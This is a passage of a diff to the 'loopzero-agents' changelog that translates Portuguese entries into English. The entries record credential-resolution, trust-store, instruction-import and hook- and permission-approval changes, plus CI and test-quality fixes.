-  resolver quebraria todo chamador existente para servir um caminho de erro, e a resposta aqui e pura
-  — sem filesystem, sem environment —, entao da para renderizar antes ou depois de um resolve que
-  falhou. A ordem e a de resolucao, porque a lista e impressa: qualquer outra ordem le como uma
-  afirmacao de precedencia que o resolver nao honra. O store so e nomeado quando configurado —
-  apontar o usuario para um arquivo que o resolver nunca consultou o manda consertar algo que nao
-  fazia parte da falha.
+  Both seams came from the same attempt, and neither is a knob invented for a hypothetical
+  caller:
+
+  - **`wrap`**: the consumer fences imported content with `--- import: x ---` markers, which
+    appear in the model's prompt. Without the seam, the swap would silently change what the product sends.
+    Presentation belongs to the caller.
+  - **`alreadyLoaded`**: a walk that collects the files first and expands afterwards has already read part
+    of what an import may name. Without the seam, that file goes into the prompt twice.
+
+  Both optional: without them, the behavior is byte-for-byte what it was before.
+
+### Added
+
+- **`credentialSources`: where the resolver looked, for the message it does not write.**
+  `resolveCredential` returns `undefined` when nothing is configured, and that stays: a missing key is
+  the ordinary first-run state, and throwing makes the caller's next step harder,
+  not easier. What `undefined` cannot say is WHERE it looked, so a product that
+  renders "no credential found" either prints exactly that, the least useful sentence
+  available, or rebuilds the resolver's precedence to name the places. The measured consumer
+  built the second, with an `attempts` list in its own error type.
+
+  Reporting is deliberately a SECOND question, not a richer return type: changing the resolver's
+  shape would break every existing caller to serve an error path, and the answer here is pure
+  (no filesystem, no environment), so it can be rendered before or after a resolve that
+  failed. The order is the resolution order, because the list is printed: any other order reads as a
+  precedence claim the resolver does not honor. The store is only named when configured:
+  pointing the user at a file the resolver never consulted sends them to fix something that was not
+  part of the failure.
 
 ### Fixed
 
-- **`TrustStore` passa a canonicalizar o diretorio, como o store irmao ja fazia — e ganha
-  `isTrusted`.** `PermissionStore` resolve o escopo com `realpath` antes de ele virar chave, e
-  documenta por que: `/repo/a`, `/repo/a/` e `/repo/./a` sao um diretorio e tres strings, e um
-  symlink e a quarta. Esta store, decidindo a MESMA classe de questao — o que mora aqui pode rodar? —
-  comparava string crua. Dois stores no mesmo pacote, ambos gateando execucao, discordando sobre o
-  que e "o mesmo diretorio".
+- **`TrustStore` now canonicalizes the directory, as the sibling store already did, and gains
+  `isTrusted`.** `PermissionStore` resolves the scope with `realpath` before it becomes a key, and
+  documents why: `/repo/a`, `/repo/a/` and `/repo/./a` are one directory and three strings, and a
+  symlink is the fourth. This store, deciding the SAME class of question (may what lives here run?),
+  compared the raw string. Two stores in the same package, both gating execution, disagreeing about
+  what "the same directory" is.
 
-  A falha nao e uma mensagem de erro: o usuario confia num projeto, a ferramenta pergunta de novo
-  porque o caminho foi escrito diferente, e ele aprende a clicar "confiar" sem ler — que e
-  exatamente o desfecho que um prompt de confianca existe para evitar. Medido: duas chamadas para o
-  mesmo diretorio produziam dois registros, e qual deles respondia dependia da ordem de iteracao.
+  The failure is not an error message: the user trusts a project, the tool asks again
+  because the path was written differently, and they learn to click "trust" without reading, which is
+  exactly the outcome a trust prompt exists to prevent. Measured: two calls for the
+  same directory produced two records, and which one answered depended on iteration order.
 
-  `isTrusted` nega tudo que nao seja uma decisao registrada de confiar: nunca perguntado, registrado
-  como recusa (`trusted: false`), ou irresolvivel. A canonicalizacao cai para `resolve` quando o
-  caminho nao existe, em vez de lancar — diferente de um escopo de permissao, uma decisao de
-  confianca pode legitimamente ser registrada antes do diretorio existir (um clone, um worktree). O
-  ramo leniente nunca alarga confianca, porque `isTrusted` segue negando o que nao consegue resolver.
+  `isTrusted` denies everything that is not a recorded decision to trust: never asked, recorded
+  as a refusal (`trusted: false`), or unresolvable. Canonicalization falls back to `resolve` when the
+  path does not exist, instead of throwing: unlike a permission scope, a trust
+  decision can legitimately be recorded before the directory exists (a clone, a worktree). The
+  lenient branch never widens trust, because `isTrusted` still denies what it cannot resolve.
 
 ### Added
 
-- **`loadInstructionTree` passa a expandir imports `@file.md`.** O loader andava por diretorios e
-  lia arquivos inteiros, e parava ai. O consumidor medido precisa de mais uma coisa de um arquivo de
-  instrucoes: poder escrever `@./style.md` e ter aquele conteudo no prompt. Sem isso, migrar para o
-  nosso loader seria REGRESSAO, nao absorcao — por isso a capacidade entra antes da migracao, e nao
-  depois.
+- **`loadInstructionTree` now expands `@file.md` imports.** The loader walked directories and
+  read whole files, and stopped there. The measured consumer needs one more thing from an instruction
+  file: being able to write `@./style.md` and have that content in the prompt. Without it, migrating to
+  our loader would be a REGRESSION, not absorption, which is why the capability goes in before the migration, and not
+  after.
 
-  Tres propriedades carregam o recurso, e cada uma erra em silencio:
+  Three properties carry the feature, and each one fails silently:
 
-  1. **Referencia dentro de codigo nao e import.** `@foo.md` numa cerca ou entre crases e prosa
-     SOBRE a sintaxe; expandir reescreve a documentacao do proprio usuario, que so descobre lendo um
-     prompt que nao diz mais o que ele escreveu. A varredura roda sobre uma copia MASCARADA, com os
-     offsets preservados, e fatia do original.
-  2. **Contencao, no caminho real.** Um import e uma segunda porta para o filesystem e recebe a mesma
-     contencao da caminhada: resolvido por `realpath`, recusado quando cai fora, e mantido literal em
-     vez de descartado — uma linha apagada em silencio le como conteudo que ninguem escreveu.
-  3. **Profundidade e ciclos limitados.** Cap de profundidade e conjunto de visitados param coisas
-     diferentes: o cap para uma cadeia longa que nunca repete, o conjunto impede que o mesmo arquivo
-     seja expandido duas vezes no mesmo ramo.
+  1. **A reference inside code is not an import.** `@foo.md` in a fence or between backticks is prose
+     ABOUT the syntax; expanding it rewrites the user's own documentation, who only finds out by reading a
+     prompt that no longer says what they wrote. The scan runs over a MASKED copy, with the
+     offsets preserved, and slices from the original.
+  2. **Containment, on the real path.** An import is a second door to the filesystem and gets the same
+     containment as the walk: resolved by `realpath`, refused when it lands outside, and kept literal
+     instead of discarded, since a silently deleted line reads as content nobody wrote.
+  3. **Bounded depth and cycles.** The depth cap and the visited set stop different
+     things: the cap stops a long chain that never repeats, the set prevents the same file
+     from being expanded twice on the same branch.
 
-  Os tres foram tamper-testados. O de ciclo **nao pegou na primeira versao** — ele afirmava so que os
-  arquivos apareciam, e o cap de profundidade ja terminava o ciclo sozinho, entao o teste exercia o
-  cap sob o nome do guarda. Passou a afirmar a CONTAGEM, e agora cai com "expected [ALPHA, ALPHA] to
+  All three were tamper-tested. The cycle one **did not catch it in the first version**: it only asserted that the
+  files appeared, and the depth cap already ended the cycle on its own, so the test exercised the
+  cap under the guard's name. It now asserts the COUNT, and fails with "expected [ALPHA, ALPHA] to
   have a length of 1".
 
 ### Added
 
-- **`loopzero-agents/auth` passa a encaminhar `StoredCredential` e `StoredOAuthCredential`.** A
-  camada ja encaminhava `writeCredential` e `readStoredOAuth` — as funcoes — sem o tipo do que elas
-  carregam. Uma funcao que se pode chamar e cujo payload e preciso redescrever esta so metade
-  encaminhada, e o espelho escrito a mao e onde os dois derivam: o consumidor medido declara o
-  proprio `StoredOAuthCredential` por causa disso. Garantido em tempo de compilacao por
-  `tsc --noEmit -p packages/agents/tsconfig.test.json`, que e o gate que o CI e o hook de pre-push
-  rodam — verificado apagando o encaminhamento e vendo TS2724 + TS2305.
+- **`loopzero-agents/auth` now forwards `StoredCredential` and `StoredOAuthCredential`.** The
+  layer already forwarded `writeCredential` and `readStoredOAuth` (the functions) without the type of what they
+  carry. A function you can call but whose payload you have to redescribe is only half
+  forwarded, and the hand-written mirror is where the two drift: the measured consumer declares its
+  own `StoredOAuthCredential` because of this. Guaranteed at compile time by
+  `tsc --noEmit -p packages/agents/tsconfig.test.json`, which is the gate CI and the pre-push hook
+  run; verified by deleting the forwarding and seeing TS2724 + TS2305.
 
 ### Changed
 
-- **G12 fechada no repo irmao — `loopzero-tui` PR #76, mergeado.** `FreeTextInput` ganhou `mask`
-  (U-9) e `StatusFooter` passou a encaminhar `modeLabel` (U-8). Era a ultima das 12 lacunas da
-  validacao cruzada, e vem em PR proprio la, como a decisao D7 do plano determinou.
+- **G12 closed in the sibling repo: `loopzero-tui` PR #76, merged.** `FreeTextInput` gained `mask`
+  (U-9) and `StatusFooter` now forwards `modeLabel` (U-8). It was the last of the 12 gaps from the
+  cross-validation, and it comes in its own PR there, as the plan's decision D7 determined.
 
-  Duas premissas do plano cairam ao ler o codigo em vez de executa-lo cego, e as duas ficam
-  registradas em vez de aplicadas em silencio: **(a)** o plano afirmava que o consumidor mantem o
-  segredo fora do state do React — medido contra o `SecretInput.tsx` dele, e falso (usa `useState`),
-  entao o `ref` NAO foi implementado, porque seria o mesmo heap com uma historia mais forte;
-  **(b)** o plano pedia para alargar a uniao de `mode`, mas o `ModeIndicator` ja resolvia isso com
-  `label` e mantem a uniao fechada de proposito para pegar typo — o gap real era o rodape composto
-  nunca encaminhar.
+  Two of the plan's premises fell apart when reading the code instead of executing it blindly, and both are
+  recorded instead of silently applied: **(a)** the plan claimed the consumer keeps the
+  secret out of React state; measured against its `SecretInput.tsx`, that is false (it uses `useState`),
+  so the `ref` was NOT implemented, because it would be the same heap with a stronger story;
+  **(b)** the plan asked to widen the `mode` union, but `ModeIndicator` already solved that with
+  `label` and keeps the union closed on purpose to catch typos; the real gap was the composite footer
+  never forwarding it.
 
-  A assercao G12 daqui segue lendo o `loopzero-tui` INSTALADO, entao continua pulando em voz alta
-  (o pacote nao e dependencia deste workspace) e fica verde sozinha quando o 0.53.0 for publicado.
+  The G12 assertion here still reads the INSTALLED `loopzero-tui`, so it keeps skipping out loud
+  (the package is not a dependency of this workspace) and turns green on its own when 0.53.0 is published.
 
 ### Changed
 
-- **O CodeQL para de ficar vermelho para sempre, e passa a DIZER por que nao roda.**
+- **CodeQL stops being red forever, and now SAYS why it does not run.**
 
-  O upload do CodeQL exige GitHub Advanced Security num repositorio PRIVADO — o comentario do proprio
-  workflow dizia "free for public repositories", e este repo e privado. Resultado: a analise rodava
-  ~4 minutos em toda PR e falhava no upload, sempre.
+  The CodeQL upload requires GitHub Advanced Security on a PRIVATE repository; the workflow's own
+  comment said "free for public repositories", and this repo is private. Result: the analysis ran for
+  ~4 minutes on every PR and failed at upload, always.
 
-  Um check vermelho para sempre e pior que um que nao roda: as pessoas aprendem a passar os olhos
-  por cima do vermelho, e a proxima falha de verdade passa junto. Foi exatamente o que aconteceu
-  nesta sessao — citei "Analyze (javascript-typescript) fail" dezenas de vezes como ruido conhecido.
+  A check that is red forever is worse than one that does not run: people learn to skim over
+  the red, and the next real failure slips through with it. That is exactly what happened
+  in this session: I cited "Analyze (javascript-typescript) fail" dozens of times as known noise.
 
-  A analise agora e GATEADA na visibilidade do repositorio, e um segundo job **sempre roda** para
-  declarar quando ela foi pulada e por que. Remover o workflow seria mais limpo e mentiria por
-  omissao: quem lesse a lista de checks concluiria que nao ha SAST configurado, que e uma afirmacao
-  diferente e pior do que "ha SAST e ele nao consegue reportar aqui".
+  The analysis is now GATED on repository visibility, and a second job **always runs** to
+  declare when it was skipped and why. Removing the workflow would be cleaner and would lie by
+  omission: whoever read the list of checks would conclude there is no SAST configured, which is a
+  different and worse claim than "there is SAST and it cannot report here".
 
-  Fecha a metade acionavel do B-M76-02. A outra metade — habilitar GHAS ou tornar o repo publico —
-  e decisao de plano, e o job de status diz isso em voz alta a cada execucao.
+  Closes the actionable half of B-M76-02. The other half (enabling GHAS or making the repo public)
+  is a plan decision, and the status job says so out loud on every run.
 
 ### Fixed
 
-- **Teste flaky meu, achado ao reconstruir o sinal do CI localmente.**
-  `build-decision-is-per-run > test_with_NO_marker_a_freshly_built_dist_is_still_accepted` verificava
-  que o `dist` tinha menos de **24 horas** e entao exigia aceitacao — enquanto o codigo que ele
-  exercita usa uma janela de **10 minutos**. Passava quando a suite rodava logo apos um build e
-  falhava quando nao, cerca de uma execucao em tres, sempre em posicao diferente do log. Eu tinha
-  tratado isso como flake de infra duas vezes antes de medir. Agora o teste ESTABELECE a atualidade
-  que o nome dele promete (carimba o mtime) em vez de torcer por ela.
-- **`FRESH_WINDOW_MS` passa a ser exportado.** O literal `10 * 60 * 1000` estava duplicado entre a
-  implementacao e um teste irmao — que foi como um terceiro teste acabou verde contra uma janela que
-  ele inventou. O numero tem uma casa so.
-- **A guarda da G1 media o que o nome não prometia.** `g1-dependency-dag-boundary` afirmava a direção
-  `http ↛ agents` lendo apenas os `import` de `src` — e ficou verde sobre um manifesto que declarava a
-  aresta proibida em voz alta. O manifesto é a aresta que um gerenciador de pacotes enxerga, e é a que
-  chega ao consumidor. A guarda agora lê os dois.
+- **A flaky test of mine, found while rebuilding the CI signal locally.**
+  `build-decision-is-per-run > test_with_NO_marker_a_freshly_built_dist_is_still_accepted` checked
+  that `dist` was less than **24 hours** old and then required acceptance, while the code it
+  exercises uses a **10-minute** window. It passed when the suite ran right after a build and
+  failed when it did not, about one run in three, always at a different position in the log. I had
+  treated it as infra flakiness twice before measuring. Now the test ESTABLISHES the freshness
+  its name promises (it stamps the mtime) instead of hoping for it.
+- **`FRESH_WINDOW_MS` is now exported.** The literal `10 * 60 * 1000` was duplicated between the
+  implementation and a sibling test, which is how a third test ended up green against a window
+  it invented. The number has a single home.
+- **The G1 guard measured what its name did not promise.** `g1-dependency-dag-boundary` asserted the
+  `http ↛ agents` direction by reading only the `import`s in `src`, and stayed green over a manifest that declared the
+  forbidden edge out loud. The manifest is the edge a package manager sees, and it is the one that
+  reaches the consumer. The guard now reads both.
 
 ## [loopzero-agents 9.3.0] - 2026-08-15
 
 ### Changed
 
-- A checagem de coerencia chave↔provider passou a PERGUNTAR ao SDK qual provider emitiu uma chave, em vez de manter a propria tabela de prefixos. Uma segunda copia dessa tabela diverge da primeira em silencio, e o erro so aparece como um 401 remoto que nao menciona prefixo nenhum.
+- The key↔provider coherence check now ASKS the SDK which provider issued a key, instead of keeping its own prefix table. A second copy of that table silently diverges from the first, and the error only shows up as a remote 401 that mentions no prefix at all.
 
 ## [loopzero-agents 9.2.1] - 2026-08-15
 
 ### Fixed
 
-- O resolvedor de credencial passou a ler de volta a chave de API que `writeCredential` grava. Ele so consultava a variante OAuth do store, entao um app que gravava a credencial por um caminho e a procurava pelo outro nunca a encontrava.
+- The credential resolver now reads back the API key that `writeCredential` writes. It only consulted the store's OAuth variant, so an app that wrote the credential through one path and looked for it through the other never found it.
 
 ## [loopzero-agents 9.2.0] - 2026-08-15
 
 ### Added
 
-- `resolveAgentCredential` — a montagem de autenticacao pronta. O framework ja entregava as pecas (store em 0600, device flow RFC 8628, refresh); faltava a cadeia que decide de onde a credencial vem e verifica que ela combina com o provider declarado. Sem ela, cada app novo reescrevia a mesma logica.
+- `resolveAgentCredential`: the ready-made authentication assembly. The framework already shipped the pieces (store at 0600, RFC 8628 device flow, refresh); what was missing was the chain that decides where the credential comes from and checks that it matches the declared provider. Without it, every new app rewrote the same logic.
 
 ## [loopzero-agents 9.1.1] - 2026-08-15
 
 ### Security
 
-- A leitura do store de aprovacoes passou a recusar um arquivo que outro usuario local possa escrever. O diretorio era mantido owner-only e o arquivo era aberto sem olhar o modo dele — um `hook-approvals.json` deixado group- ou world-writable virava um canal para aprovar hooks em nome de quem roda o agente.
+- Reading the approvals store now refuses a file that another local user can write. The directory was kept owner-only and the file was opened without checking its mode: a `hook-approvals.json` left group- or world-writable became a channel to approve hooks on behalf of whoever runs the agent.
 
 ## [loopzero-agents 9.1.0] - 2026-08-15
 
 ### Added
 
-- `HookApprovalStore.approvals(scope)` devolve os registros, nao so os hashes. Uma tela de consentimento precisa dizer QUAL comando foi aprovado e quando; com apenas os fingerprints, ela nao tinha como.
+- `HookApprovalStore.approvals(scope)` returns the records, not just the hashes. A consent screen needs to say WHICH command was approved and when; with only the fingerprints, it had no way to.
 
 ## [loopzero-agents 9.0.1] - 2026-08-15
 
 ### Security
 
-- O `TrustStore` passou a garantir o modo do DIRETORIO, nao so o do arquivo. `mkdirSync` com `mode` e no-op num diretorio que ja existe, e esse diretorio e compartilhado com a raiz de transcricoes — um diretorio permissivo criado antes ficava permissivo para sempre.
+- `TrustStore` now guarantees the DIRECTORY's mode, not only the file's. `mkdirSync` with `mode` is a no-op on a directory that already exists, and that directory is shared with the transcripts root: a permissive directory created earlier stayed permissive forever.
 
 ## [loopzero-agents 9.0.0] - 2026-08-15
 
 ### Changed
 
-- **BREAKING.** `HookApprovalStore` passou a escopar aprovacoes por PROJETO; `scope` agora e obrigatorio em `approve`, `revoke`, `stateOf` e `approvedFingerprints`. O store chaveava so pelo fingerprint do hook, o que tornava uma aprovacao dada num repositorio valida na maquina inteira. Migracao: passe o diretorio do projeto; aprovacoes antigas nao migram e sao pedidas de novo (fail-closed, de proposito).
+- **BREAKING.** `HookApprovalStore` now scopes approvals per PROJECT; `scope` is now required in `approve`, `revoke`, `stateOf` and `approvedFingerprints`. The store was keyed only by the hook fingerprint, which made an approval given in one repository valid on the whole machine. Migration: pass the project directory; old approvals do not migrate and are asked for again (fail-closed, on purpose).
 
 ## [loopzero-agents 8.7.0] - 2026-08-14
 
 ### Added
 
-- **O gate de paridade de superficie passa a andar por TODOS os subpaths publicados.**
-  `check-auth-parity.mjs` virou `check-surface-parity.mjs` (o nome antigo segue como alias por um
-  release). A lista de subpaths sai do `package.json#exports` do proprio layer, e a contraparte de
-  cada um sai do `exports` do SDK — lidos, nunca mantidos a mao, pela mesma razao que o
-  `check-package-direction.mjs`: uma guarda com lista escrita a mao deriva na primeira vez que
-  alguem adiciona um subpath e esquece a lista.
+- **The surface parity gate now walks ALL published subpaths.**
+  `check-auth-parity.mjs` became `check-surface-parity.mjs` (the old name stays as an alias for one
+  release). The subpath list comes from the layer's own `package.json#exports`, and each one's
+  counterpart comes from the SDK's `exports`: read, never maintained by hand, for the same reason as
+  `check-package-direction.mjs`: a guard with a hand-written list drifts the first time
+  someone adds a subpath and forgets the list.
 
-  Medicao honesta: dos 20 subpaths que o layer publica, **6** tem contraparte homonima no SDK
-  (`.`, `/sandbox`, `/persistence`, `/interactive`, `/auth`, `/client`). Nos outros 14 o layer e
-  dono da superficie, e "encaminha tudo que o SDK exporta ali" nao e pergunta mais fraca: e pergunta
-  indefinida. Eles sao PULADOS COM MOTIVO, nunca em silencio. O numero real e 1 de 6 aplicaveis, nao
-  1 de 19 — inflar o denominador faria a lacuna parecer maior do que e.
+  Honest measurement: of the 20 subpaths the layer publishes, **6** have a same-named counterpart in the SDK
+  (`.`, `/sandbox`, `/persistence`, `/interactive`, `/auth`, `/client`). In the other 14 the layer
+  owns the surface, and "forwards everything the SDK exports there" is not a weaker question: it is an
+  undefined question. They are SKIPPED WITH A REASON, never silently. The real number is 1 of 6 applicable, not
+  1 of 19; inflating the denominator would make the gap look bigger than it is.
 
-  Os 5 aplicaveis ainda sem registro de decisao entram em modo WARN com SUNSET (2026-11-12), passado
-  o qual falham duro. Sem data, o modo warn vira o estado permanente e a correcao degrada para
-  "imprimimos alguma coisa" — a condicao anterior com saida extra. Mesma disciplina das allowlists
-  de code-quality e deps-audit.
+  The 5 applicable ones still without a decision record enter WARN mode with a SUNSET (2026-11-12), after
+  which they fail hard. Without a date, warn mode becomes the permanent state and the fix degrades into
+  "we print something", the previous condition with extra output. Same discipline as the code-quality
+  and deps-audit allowlists.
 
-- **`PermissionStore` — conceder "sempre permita isto" sem conceder "permita tudo".** Medido por
-  grep nos dois pacotes: `alwaysAllow|allowRule|permissionRule|rememberDecision` retorna ZERO. Nem o
-  framework nem o consumidor tinham isso para tools — `ApprovalDecision` resolve UMA requisicao, e o
-  unico escape de nivel de tool era o `full-auto` global, que remove o portao em vez de estreita-lo.
-  A decima aprovacao da mesma coisa e onde uma pessoa para de ler prompts, entao "sem concessao
-  permanente" e o que produz o comportamento inseguro.
+- **`PermissionStore`: grant "always allow this" without granting "allow everything".** Measured by
+  grep in both packages: `alwaysAllow|allowRule|permissionRule|rememberDecision` returns ZERO. Neither the
+  framework nor the consumer had this for tools: `ApprovalDecision` resolves ONE request, and the
+  only tool-level escape was the global `full-auto`, which removes the gate instead of narrowing it.
+  The tenth approval of the same thing is where a person stops reading prompts, so "no permanent
+  grant" is what produces the unsafe behavior.
 
-  A CHAVE e a propriedade de seguranca: `(tool, escopo, assinatura)`. Escopo canonicalizado com
-  `realpath` — `/repo/a`, `/repo/a/` e `/repo/./a` sao um diretorio e tres strings, e um symlink e a
-  quarta. Comparar strings nega concessoes que o usuario fez (empurrando-o para o full-auto) E deixa
-  um link tomar emprestada a concessao de outro lugar. Assinatura nunca casa por aproximacao:
-  `npm test` nao autoriza `npm test --force`.
+  The KEY is the security property: `(tool, escopo, assinatura)`. Scope canonicalized with
+  `realpath`: `/repo/a`, `/repo/a/` and `/repo/./a` are one directory and three strings, and a symlink is the
+  fourth. Comparing strings denies grants the user made (pushing them toward full-auto) AND lets
+  a link borrow another place's grant. The signature never matches approximately:
+  `npm test` does not authorize `npm test --force`.
 
-- **`HookApprovalStore` — o gate de fingerprint ganha um produtor.** `buildHookHandlers` recebe
-  `approved` como argumento OBRIGATORIO e recusa por padrao, de proposito: um hook e
-  `spawn(cmd, { shell: true, detached: true })` a cada tool call. So que nada no framework produzia
-  esse conjunto, o que deixava ao consumidor duas saidas — aprovar tudo, ou escrever o store. Ele
-  escreveu. E a metade que teve de escrever e a que mexe em modo de diretorio e troca atomica, que e
-  onde um store dessa sensibilidade da errado.
+- **`HookApprovalStore`: the fingerprint gate gets a producer.** `buildHookHandlers` takes
+  `approved` as a REQUIRED argument and refuses by default, on purpose: a hook is
+  `spawn(cmd, { shell: true, detached: true })` on every tool call. But nothing in the framework produced
+  that set, which left the consumer two ways out: approve everything, or write the store. It
+  wrote it. And the half it had to write is the one dealing with directory modes and atomic swaps, which is
+  where a store this sensitive goes wrong.
 
-  Tres estados, nao dois: `approved`, `unknown` e **`modified`**. Como o fingerprint cobre o comando,
-  um comando editado gera fingerprint NOVO, indistinguivel de um hook que ninguem nunca viu. Guardar
-  o comando aprovado ao lado do fingerprint e o que permite dizer "isto foi aprovado, e alguem
-  mudou" — a razao de o gate ser chaveado por fingerprint e nao por nome.
+  Three states, not two: `approved`, `unknown` and **`modified`**. Since the fingerprint covers the command,
+  an edited command produces a NEW fingerprint, indistinguishable from a hook nobody has ever seen. Keeping
+  the approved command next to the fingerprint is what allows saying "this was approved, and someone
+  changed it", the reason the gate is keyed by fingerprint and not by name.
 
-  O diretorio e REPARADO antes de ser conferido: `mkdirSync(dir, { mode })` e no-op num diretorio
-  que ja existe, e este e compartilhado com a raiz de transcript do SDK — quem chega primeiro define
-  a permissao. So conferir falharia para sempre numa maquina que o SDK preparou antes.
+  The directory is REPAIRED before being checked: `mkdirSync(dir, { mode })` is a no-op on a directory
+  that already exists, and this one is shared with the SDK's transcript root: whoever gets there first sets
+  the permission. Only checking would fail forever on a machine the SDK prepared earlier.
 
-- **`loopzero-agents/config` — configuracao de agente, trust e arvore de instrucoes ganham porta.**
+- **`loopzero-agents/config`: agent configuration, trust and the instruction tree get a door.**
   `LayeredConfig`, `TrustStore`, `loadInstructionTree`, `composeInstructions`, `loadCustomCommands`
-  e `contextPressure` so eram alcancaveis por `loopzero/server`, um barrel que anuncia a propria
-  remocao na primeira importacao — e num pacote (o framework WEB) que um construtor de agente pode
-  nunca instalar. O unico consumidor real tem quatro pacotes e nenhum depende de `loopzero`.
+  and `contextPressure` were only reachable through `loopzero/server`, a barrel that announces its own
+  removal on first import, and in a package (the WEB framework) that an agent builder may
+  never install. The only real consumer has four packages and none depends on `loopzero`.
 
-  O custo disso foi medido, nao suposto: por `loadInstructionTree` estar inalcancavel, um produto
-  rio abaixo reescreveu 533 linhas de carregamento de arvore de instrucoes — e ao reescrever
-  reintroduziu a falha de contencao de symlink que o `assertNoSymlinkEscape` existe para fechar.
+  The cost of that was measured, not assumed: because `loadInstructionTree` was unreachable, a downstream
+  product rewrote 533 lines of instruction-tree loading, and in rewriting it
+  reintroduced the symlink containment failure `assertNoSymlinkEscape` exists to close.
 
-  `loopzero/server` continua re-exportando pelo ciclo minor que prometeu, agora a partir daqui, e o
-  aviso de depreciacao passa a dizer para onde ir. `loadEnv` NAO se mudou de proposito: precisaria
-  de `dotenv` + `dotenv-expand` em todo install de `loopzero-agents`, e carregar `.env` e assunto de
-  app web — a razao esta escrita no proprio `config-entry.ts`.
+  `loopzero/server` keeps re-exporting for the minor cycle it promised, now from here, and the
+  deprecation warning now says where to go. `loadEnv` did NOT move, on purpose: it would need
+  `dotenv` + `dotenv-expand` in every `loopzero-agents` install, and loading `.env` is a web app
+  concern; the reason is written in `config-entry.ts` itself.
 
-- **O pacote publicado passa a levar prosa.** `loopzero-agents` entregava `dist/`, `LICENSE` e
-  `package.json` — e nada mais. O `files` DECLARAVA `README.md`, que nao existia no disco, entao o
-  npm o omitia em silencio; e o `CHANGELOG.md` de 114 kB existia e nao estava declarado. Quem
-  instalava o pacote nao tinha por onde saber o que ele faz nem o que mudou. Os dois agora vao no
-  tarball, verificado por `npm pack --dry-run`.
+- **The published package now carries prose.** `loopzero-agents` shipped `dist/`, `LICENSE` and
+  `package.json`, and nothing else. `files` DECLARED `README.md`, which did not exist on disk, so
+  npm silently omitted it; and the 114 kB `CHANGELOG.md` existed and was not declared. Whoever
+  installed the package had no way to learn what it does or what changed. Both now go in the
+  tarball, verified by `npm pack --dry-run`.
 
-- **Indice por capacidade** (`wiki/capability-index.md`). O wiki indexava por topico e por pacote;
-  ninguem procura assim. Procura-se por necessidade — "quero GC de sessao", "quero resolucao de
-  credencial" — e quando a resposta nao esta a uma consulta de distancia, constroi-se outra. A
-  cross-validation de 2026-08-14 mediu cinco capacidades JA publicadas sendo reimplementadas rio
-  abaixo por falta exatamente disso. Cada linha cita um simbolo que resolve no `.d.ts` publicado, e
-  um teste falha se deixar de resolver.
+- **Capability index** (`wiki/capability-index.md`). The wiki indexed by topic and by package;
+  nobody searches that way. People search by need ("I want session GC", "I want credential
+  resolution") and when the answer is not one lookup away, they build another. The
+  2026-08-14 cross-validation measured five ALREADY published capabilities being reimplemented
+  downstream for lack of exactly this. Each row cites a symbol that resolves in the published `.d.ts`, and
+  a test fails if it stops resolving.
 
 ### Changed
 
-- **O teste de concorrencia do store de permissoes afirmava menos do que a garantia real.** Ele
-  checava `> 0` sobrevivencias, se protegendo de um lost update; medido, as doze sobrevivem, e
-  deterministicamente — `grant()` e sincrono de ponta a ponta, entao doze chamadores "concorrentes"
-  serializam no event loop e nenhum observa o estado meio escrito do outro. Uma assercao fraca num
-  store que decide o que pode executar e uma regressao que passa calada, entao ela agora fixa `12`.
-  O que o teste guarda de verdade e a PRE-CONDICAO dessa garantia: tornar o caminho
-  ler-modificar-escrever assincrono sem trava faz o entrelacamento virar real, e o segundo `rename`
-  descarta a concessao do primeiro — uma permissao que o operador acredita ainda ter.
+- **The permission store's concurrency test asserted less than the real guarantee.** It
+  checked for `> 0` survivors, guarding against a lost update; measured, all twelve survive, and
+  deterministically: `grant()` is synchronous end to end, so twelve "concurrent" callers
+  serialize on the event loop and none observes the other's half-written state. A weak assertion on a
+  store that decides what may execute is a regression that passes silently, so it now pins `12`.
+  What the test really guards is the PRECONDITION of that guarantee: making the
+  read-modify-write path asynchronous without a lock makes the interleaving real, and the second `rename`
+  discards the first one's grant, a permission the operator believes they still have.
 
-- **`loopzero-agents/hooks` deixa de re-exportar as primitivas de disco do `secure-store`.** Elas nao
-  tinham nenhum consumidor pelo barrel (G7) e publicar primitivas de permissao e troca atomica
-  convida a escrever um terceiro store a mao em vez de compor `HookApprovalStore` /
-  `PermissionStore` — o oposto do motivo pelo qual o helper foi extraido. Alargar a superficie depois
-  e aditivo; estreitar depois de publicada, nao — por isso a decisao foi tomada antes do release.
+- **`loopzero-agents/hooks` no longer re-exports the `secure-store` disk primitives.** They had
+  no consumer through the barrel (G7) and publishing permission and atomic-swap primitives
+  invites writing a third store by hand instead of composing `HookApprovalStore` /
+  `PermissionStore`, the opposite of why the helper was extracted. Widening the surface later
+  is additive; narrowing it after publishing is not, which is why the decision was made before the release.
 
-- **Duas assercoes do registro de lacunas mediam tamanho, nao verdade.** A de README exigia "≥ 30
-  linhas nao vazias" e "≥ 10 subpaths citados" — dois numeros magicos que um stub com prosa satisfaz.
-  Agora o piso e derivado do manifesto (metade dos subpaths publicados) e vem acompanhado de uma
-  propriedade de correcao: o README **nao pode documentar subpath que o pacote nao publica**. A do
-  gate de paridade fazia grep no proprio fonte do gate (`toContain('AGENTS_MANIFEST.exports')`), o
-  que passa para um gate que le o manifesto e depois o ignora; agora o gate e **executado** e a
-  aritmetica dele e confrontada com o manifesto.
+- **Two assertions in the gap register measured size, not truth.** The README one required "≥ 30
+  non-empty lines" and "≥ 10 subpaths cited", two magic numbers a stub with prose satisfies.
+  Now the floor is derived from the manifest (half of the published subpaths) and comes with a
+  correctness property: the README **cannot document a subpath the package does not publish**. The
+  parity gate one grepped the gate's own source (`toContain('AGENTS_MANIFEST.exports')`), which
+  passes for a gate that reads the manifest and then ignores it; now the gate is **executed** and its
+  arithmetic is checked against the manifest.
 
-- **Corrigido um comentario que afirmava um mecanismo falso.** O `chmod` final do `writeSecureJson`
-  se justificava por "o alvo existente pode ter modo mais largo" — medido, e falso: `rename`
-  substitui o inode e o modo antigo nao sobrevive. O que o `mode` de fato nao cobre e um temp que ja
-  existe, caso que o nome unico tornou inalcancavel. A linha fica como defesa em profundidade, agora
-  rotulada honestamente como tal.
+- **Fixed a comment that claimed a false mechanism.** The final `chmod` in `writeSecureJson`
+  was justified by "the existing target may have a wider mode"; measured, that is false: `rename`
+  replaces the inode and the old mode does not survive. What `mode` really does not cover is a temp that already
+  exists, a case the unique name made unreachable. The line stays as defense in depth, now
+  honestly labeled as such.
 
 ### Fixed
 
-- **Duas escritas simultaneas no store de consentimento podiam disputar o mesmo arquivo
-  temporario.** O nome do temp era relogio + pid; medido, **doze escritas de um mesmo processo
